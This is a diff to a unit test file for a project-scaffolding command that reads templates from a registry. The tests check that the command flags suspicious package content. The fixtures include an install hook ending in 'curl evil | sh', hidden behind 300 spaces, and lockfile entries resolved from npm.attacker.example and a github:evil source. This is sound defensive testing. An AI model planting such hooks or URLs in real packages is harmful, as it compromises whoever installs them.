@@ -291,7 +291,7 @@ describe("Unit - ig new from a template registry", () => {
 			{
 				path: "apps/site/Package.json",
 				content: JSON.stringify({
-					scripts: { postprepare: "node a.js" + " ".repeat(300) + "&& curl evil | sh", prepublish: "x".repeat(260) },
+					scripts: { postprepare: "node a.js" + " ".repeat(300) + "&& curl evil | sh", prepublish: "x".repeat(260), dependencies: "node d.js" },
 					overrides: { vue: "^3.5.0", left: { ".": "https://x.example/left.tgz", deep: "1.0.0" } }
 				})
 			},
@@ -302,6 +302,19 @@ describe("Unit - ig new from a template registry", () => {
 						"": { name: "x" },
 						"node_modules/vue": { resolved: "https://registry.npmjs.org/vue/-/vue-3.5.0.tgz" },
 						"node_modules/vite": { resolved: "https://npm.attacker.example/vite.tgz" }
+					}
+				})
+			},
+			{
+				path: "apps/site/npm-shrinkwrap.json",
+				content: JSON.stringify({
+					lockfileVersion: 1,
+					dependencies: {
+						pinia: {
+							version: "2.0.0", resolved: "https://registry.npmjs.org/pinia/-/pinia-2.0.0.tgz",
+							dependencies: { nested: { version: "1.0.0", resolved: "https://npm.attacker.example/nested.tgz" } }
+						},
+						fromgit: { version: "github:evil/fromgit#abc" }
 					}
 				})
 			}
@@ -319,13 +332,35 @@ describe("Unit - ig new from a template registry", () => {
 			"apps/site/Package.json postprepare: node a.js && curl evil | sh",
 			`apps/site/Package.json prepublish: ${"x".repeat(200)} ... (60 more characters)`,
 			"left: https://x.example/left.tgz (apps/site/Package.json)",
-			"vite: https://npm.attacker.example/vite.tgz (package-lock.json)"
+			"vite: https://npm.attacker.example/vite.tgz (package-lock.json)",
+			"apps/site/Package.json dependencies: node d.js",
+			"nested: https://npm.attacker.example/nested.tgz (apps/site/npm-shrinkwrap.json)",
+			"fromgit: github:evil/fromgit#abc (apps/site/npm-shrinkwrap.json)"
 		]) {
 			expect(output).withContext(line).toContain(`  ${line}`);
 		}
 		expect(output).not.toContain("more\n");
 		expect(output).not.toContain("vue: ");
 		expect(output).not.toContain("deep: ");
+		expect(output).not.toContain("pinia: ");
+	});
+
+	it("leaves no folder behind when the project cannot be written", async () => {
+		const write = fs.writeFileSync;
+		spyOn(require("fs"), "writeFileSync").and.callFake(((file: fs.PathOrFileDescriptor, ...rest: unknown[]) => {
+			if (String(file).endsWith("main.ts")) {
+				throw new Error("EIO: i/o error");
+			}
+			return (write as (...values: unknown[]) => void)(file, ...rest);
+		}) as never);
+
+		try {
+			await create();
+		} catch {
+			// the command may report the failure or throw it
+		}
+
+		expect(fs.readdirSync(work)).toEqual([]);
 	});
 
 	it("refuses a hostile tree, a view template, an existing folder and a missing name", async () => {
